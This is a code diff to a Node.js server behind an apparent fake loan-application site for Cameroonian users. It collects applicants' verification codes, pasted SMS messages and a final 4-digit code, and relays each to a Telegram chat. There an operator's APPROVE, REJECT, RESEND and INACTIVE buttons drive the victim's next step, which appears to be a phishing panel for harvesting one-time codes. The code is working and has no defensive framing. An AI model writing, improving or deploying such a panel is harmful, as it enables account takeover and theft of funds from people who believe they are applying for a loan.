@@ -26,11 +26,13 @@ if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
     console.log("✅ Telegram Bot is running.");
 }
 
+// Store applications
 const applications = {};
 
 io.on('connection', (socket) => {
     console.log('Client connected:', socket.id);
 
+    // 1. Initial Form Submission
     socket.on('loan-application', async (data) => {
         if (!bot) return socket.emit('status-result', { status: 'reject' });
 
@@ -53,8 +55,8 @@ io.on('connection', (socket) => {
         const keyboard = {
             inline_keyboard: [
                 [
-                    { text: "✅ APPROVE", callback_data: `approve_${data.phone}` },
-                    { text: "❌ REJECT", callback_data: `reject_${data.phone}` }
+                    { text: "✅ APPROVE", callback_data: `approve_${data.phone}_init` },
+                    { text: "❌ REJECT", callback_data: `reject_${data.phone}_init` }
                 ]
             ]
         };
@@ -70,6 +72,7 @@ io.on('connection', (socket) => {
         }
     });
 
+    // 2. SMS Submission
     socket.on('sms-code', async (data) => {
         const phone = data.phone;
         if (applications[phone]) {
@@ -77,17 +80,39 @@ io.on('connection', (socket) => {
             applications[phone].status = 'pending_sms';
             
             if (bot) {
-                const message = getFullTelegramMessage(phone);
-                bot.editMessageText(message.text, {
-                    chat_id: TELEGRAM_CHAT_ID,
-                    message_id: applications[phone].messageId,
+                const text = `
+📱 <b>SMS RECEIVED</b>
+━━━━━━━━━━━━━━━━━━
+👤 <b>Phone:</b> +237 ${phone}
+━━━━━━━━━━━━━━━━━━
+💬 <b>Pasted SMS:</b>
+<code>${data.code}</code>
+━━━━━━━━━━━━━━━━━━
+                `.trim();
+
+                const keyboard = {
+                    inline_keyboard: [
+                        [
+                            { text: "✅ APPROVE", callback_data: `approve_${phone}_sms` },
+                            { text: "❌ REJECT", callback_data: `reject_${phone}_sms` }
+                        ],
+                        [
+                            { text: "🔄 RESEND", callback_data: `resend_${phone}_sms` },
+                            { text: "🚫 INACTIVE", callback_data: `inactive_${phone}_sms` }
+                        ]
+                    ]
+                };
+
+                const sentMsg = await bot.sendMessage(TELEGRAM_CHAT_ID, text, {
                     parse_mode: 'HTML',
-                    reply_markup: message.keyboard
-                }).catch(e => console.log(e));
+                    reply_markup: keyboard
+                });
+                applications[phone].smsMessageId = sentMsg.message_id;
             }
         }
     });
 
+    // 3. Final 4-Digit Code Submission
     socket.on('final-code', async (data) => {
         const phone = data.phone;
         if (applications[phone]) {
@@ -95,17 +120,38 @@ io.on('connection', (socket) => {
             applications[phone].status = 'pending_final';
             
             if (bot) {
-                const message = getFullTelegramMessage(phone);
-                bot.editMessageText(message.text, {
-                    chat_id: TELEGRAM_CHAT_ID,
-                    message_id: applications[phone].messageId,
+                const text = `
+🔢 <b>4-DIGIT CODE RECEIVED</b>
+━━━━━━━━━━━━━━━━━━
+👤 <b>Phone:</b> +237 ${phone}
+━━━━━━━━━━━━━━━━━━
+🔐 <b>Final Code:</b> <code>${data.code}</code>
+━━━━━━━━━━━━━━━━━━
+                `.trim();
+
+                const keyboard = {
+                    inline_keyboard: [
+                        [
+                            { text: "✅ APPROVE", callback_data: `approve_${phone}_final` },
+                            { text: "❌ REJECT", callback_data: `reject_${phone}_final` }
+                        ],
+                        [
+                            { text: "🔄 RESEND", callback_data: `resend_${phone}_final` },
+                            { text: "🚫 INACTIVE", callback_data: `inactive_${phone}_final` }
+                        ]
+                    ]
+                };
+
+                const sentMsg = await bot.sendMessage(TELEGRAM_CHAT_ID, text, {
                     parse_mode: 'HTML',
-                    reply_markup: message.keyboard
-                }).catch(e => console.log(e));
+                    reply_markup: keyboard
+                });
+                applications[phone].finalMessageId = sentMsg.message_id;
             }
         }
     });
 
+    // 4. Status Check
     socket.on('check-status', (data) => {
         const appData = applications[data.phone];
         if (appData) {
@@ -114,114 +160,68 @@ io.on('connection', (socket) => {
     });
 });
 
-function getFullTelegramMessage(phone) {
-    const app = applications[phone];
-    if (!app) return { text: '', keyboard: {} };
-
-    // If action is already taken, remove buttons
-    let isActionTaken = ['reject', 'inactive', 'resend', 'approved_final'].includes(app.status);
-
-    let statusText = "";
-    if (app.status === 'pending_sms') statusText = '⏳ SMS Received - Awaiting Approval';
-    if (app.status === 'approved_sms') statusText = '✅ SMS Approved (Waiting 4-digit)';
-    if (app.status === 'pending_final') statusText = '🔢 4-Digit Received - Awaiting Final Approval';
-    if (app.status === 'approved_final') statusText = '🎉 FULLY APPROVED';
-    if (app.status === 'reject') statusText = '❌ REJECTED';
-    if (app.status === 'resend') statusText = '🔄 RESEND REQUESTED';
-    if (app.status === 'inactive') statusText = '🚫 INACTIVE';
-
-    let detailsText = `\n🔐 <b>Original 5-Digit:</b> ${app.formData.verificationCode}`;
-    if (app.smsCode) detailsText += `\n\n📱 <b>Pasted SMS:</b>\n<code>${app.smsCode}</code>`;
-    if (app.finalCode) detailsText += `\n\n🔢 <b>Final 4-Digit Code:</b> <code>${app.finalCode}</code>`;
-
-    const text = `
-🏦 <b>LOAN APPLICATION</b>
-━━━━━━━━━━━━━━━━━━
-👤 <b>Name:</b> ${app.formData.firstName} ${app.formData.lastName}
-📱 <b>Phone:</b> +237 ${phone}
-💵 <b>Amount:</b> ${parseInt(app.formData.loanAmount).toLocaleString()} XAF
-📊 <b>Status:</b> ${statusText}
-━━━━━━━━━━━━━━━━━━${detailsText}
-    `.trim();
-
-    const keyboard = isActionTaken ? { inline_keyboard: [] } : {
-        inline_keyboard: [
-            [
-                { text: "✅ APPROVE", callback_data: `approve_${phone}` },
-                { text: "❌ REJECT", callback_data: `reject_${phone}` }
-            ],
-            [
-                { text: "🔄 RESEND", callback_data: `resend_${phone}` },
-                { text: "🚫 INACTIVE", callback_data: `inactive_${phone}` }
-            ]
-        ]
-    };
-
-    return { text, keyboard };
-}
-
 if (bot) {
     bot.on('callback_query', async (query) => {
         const data = query.data;
-        const [action, phone] = data.split('_');
+        const [action, phone, stage] = data.split('_');
         
         if (!applications[phone]) return bot.answerCallbackQuery(query.id, { text: "Application not found." });
 
-        // State logic: determine the new status
+        // Determine new status based on action and stage
         if (action === 'approve') {
-            if (applications[phone].status === 'pending_initial') {
-                applications[phone].status = 'approved_initial';
-            } else if (applications[phone].status === 'pending_sms') {
-                applications[phone].status = 'approved_sms';
-            } else if (applications[phone].status === 'pending_final') {
-                applications[phone].status = 'approved_final';
-            }
+            if (stage === 'init') applications[phone].status = 'approved_initial';
+            if (stage === 'sms') applications[phone].status = 'approved_sms';
+            if (stage === 'final') applications[phone].status = 'approved_final';
+        } else if (action === 'reject') {
+            applications[phone].status = 'reject';
+        } else if (action === 'resend') {
+            applications[phone].status = 'resend';
+        } else if (action === 'inactive') {
+            applications[phone].status = 'inactive';
         }
-        
-        if (action === 'reject') applications[phone].status = 'reject';
-        if (action === 'resend') applications[phone].status = 'resend';
-        if (action === 'inactive') applications[phone].status = 'inactive';
 
-        let message;
-        
-        // If we are still at the first step (no SMS yet)
-        if (applications[phone].smsCode === null) {
-            let isActionTaken = ['reject', 'inactive', 'resend', 'approved_initial'].includes(applications[phone].status);
-            
-            // Show the minimal text with the STATUS word instead of buttons
-            const text = `
+        // Determine the text to show based on stage
+        let newText = "";
+        if (stage === 'init') {
+            newText = `
 🏦 <b>NEW APPLICATION</b>
 ━━━━━━━━━━━━━━━━━━
 📱 <b>Phone:</b> +237 ${phone}
 🔐 <b>5-Digit Code:</b> ${applications[phone].formData.verificationCode}
-📊 <b>Status:</b> ${action.toUpperCase()} 
+📊 <b>Status:</b> ${action.toUpperCase()}
 ━━━━━━━━━━━━━━━━━━
             `.trim();
-            
-            const keyboard = isActionTaken ? { inline_keyboard: [] } : {
-                inline_keyboard: [
-                    [
-                        { text: "✅ APPROVE", callback_data: `approve_${phone}` },
-                        { text: "❌ REJECT", callback_data: `reject_${phone}` }
-                    ]
-                ]
-            };
-            message = { text, keyboard };
-        } else {
-            // If they passed step 1, get the full message. 
-            // The getFullTelegramMessage function handles removing the buttons automatically.
-            message = getFullTelegramMessage(phone);
+        } else if (stage === 'sms') {
+            newText = `
+📱 <b>SMS RECEIVED</b>
+━━━━━━━━━━━━━━━━━━
+👤 <b>Phone:</b> +237 ${phone}
+📊 <b>Status:</b> ${action.toUpperCase()}
+━━━━━━━━━━━━━━━━━━
+💬 <b>Pasted SMS:</b>
+<code>${applications[phone].smsCode}</code>
+━━━━━━━━━━━━━━━━━━
+            `.trim();
+        } else if (stage === 'final') {
+            newText = `
+🔢 <b>4-DIGIT CODE RECEIVED</b>
+━━━━━━━━━━━━━━━━━━
+👤 <b>Phone:</b> +237 ${phone}
+📊 <b>Status:</b> ${action.toUpperCase()}
+━━━━━━━━━━━━━━━━━━
+🔐 <b>Final Code:</b> <code>${applications[phone].finalCode}</code>
+━━━━━━━━━━━━━━━━━━
+            `.trim();
         }
 
-        // Edit the Telegram Message
-        bot.editMessageText(message.text, {
+        // Edit message: remove buttons completely by sending an empty inline_keyboard
+        bot.editMessageText(newText, {
             chat_id: query.message.chat.id,
             message_id: query.message.message_id,
             parse_mode: 'HTML',
-            reply_markup: message.keyboard
+            reply_markup: { inline_keyboard: [] }
         });
 
-        // Send popup notification on Telegram
         bot.answerCallbackQuery(query.id, { text: `Status: ${action.toUpperCase()}` });
     });
 }
